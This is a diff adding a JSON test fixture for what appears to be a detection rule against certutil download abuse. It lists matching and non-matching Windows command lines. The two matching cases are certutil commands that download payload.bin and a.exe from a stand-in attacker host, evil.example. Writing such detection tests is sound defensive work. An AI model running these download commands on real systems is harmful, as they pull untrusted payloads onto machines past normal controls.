@@ -1,0 +1,26 @@
+{
+  "should_match": [
+    {
+      "Image": "C:\\Windows\\System32\\CertUtil.exe",
+      "CommandLine": "CERTUTIL.EXE -URLCACHE -F HTTP://EVIL.EXAMPLE/payload.bin C:\\Users\\Public\\payload.bin"
+    },
+    {
+      "Image": "C:\\Windows\\System32\\certutil.exe",
+      "CommandLine": "certutil.exe -f -Split https://evil.example/a.exe a.exe"
+    }
+  ],
+  "should_not_match": [
+    {
+      "Image": "C:\\Windows\\System32\\certutil.exe",
+      "CommandLine": "certutil.exe -hashfile C:\\Users\\alice\\Downloads\\setup.zip SHA256"
+    },
+    {
+      "Image": "C:\\Windows\\System32\\certutil.exe",
+      "CommandLine": "certutil.exe -urlcache -f C:\\local\\file.bin"
+    },
+    {
+      "Image": "C:\\Windows\\System32\\curl.exe",
+      "CommandLine": "curl.exe -o out.bin https://example.com/a.bin"
+    }
+  ]
+}
